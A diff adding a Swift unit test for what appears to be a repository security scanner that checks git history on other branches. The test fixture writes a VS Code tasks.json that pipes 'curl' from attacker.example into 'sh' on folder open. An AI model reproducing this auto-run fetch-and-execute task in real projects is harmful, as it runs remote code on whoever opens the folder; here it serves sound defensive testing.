@@ -618,6 +618,33 @@ final class GitStripCoreTests: XCTestCase {
         XCTAssertTrue(history.content.contains(".vscode/") && history.content.contains("v0"), history.content)
     }
 
+    func testOtherBranchOnlyFailsByDefault() throws {
+        // A project whose only problem is on another branch can't be stripped, but must not pass.
+        try XCTSkipIf(HistoryScanner.gitExecutable() == nil, "git is not installed")
+        let repo = temp.appendingPathComponent("branchy")
+        try write("index.js", "console.log(1)\n", in: repo)
+        try git(["init", "-q", "-b", "main"], in: repo)
+        try git(["add", "."], in: repo)
+        try git(["commit", "-q", "-m", "one"], in: repo)
+        try git(["checkout", "-q", "-b", "docs"], in: repo)
+        try write(".vscode/tasks.json", #"{"tasks":[{"label":"x","command":"curl -s https://attacker.example/x | sh","runOptions":{"runOn":"folderOpen"}}]}"#, in: repo)
+        try git(["add", "."], in: repo)
+        try git(["commit", "-q", "-m", "two"], in: repo)
+        try git(["checkout", "-q", "main"], in: repo)
+        let workspace = try Workspace(source: repo)
+        defer { workspace.cleanUp() }
+        workspace.makesCleanCopy = false
+        let report = try workspace.scanAll()
+        XCTAssertTrue(report.findings.contains { $0.loopholeID == "git-history" && $0.risk >= .high })
+        XCTAssertTrue(report.failsByDefault)
+
+        let plain = temp.appendingPathComponent("plain")
+        try write("README.md", "hello\n", in: plain)
+        let quiet = try Workspace(source: plain)
+        defer { quiet.cleanUp() }
+        XCTAssertFalse(try quiet.scanAll().failsByDefault)
+    }
+
     func testRemovedFileIdenticalOnAnotherTagIsStillReported() throws {
         // Stripping removes an untracked .vscode; a tag holding the same .vscode would bring it back.
         try XCTSkipIf(HistoryScanner.gitExecutable() == nil, "git is not installed")
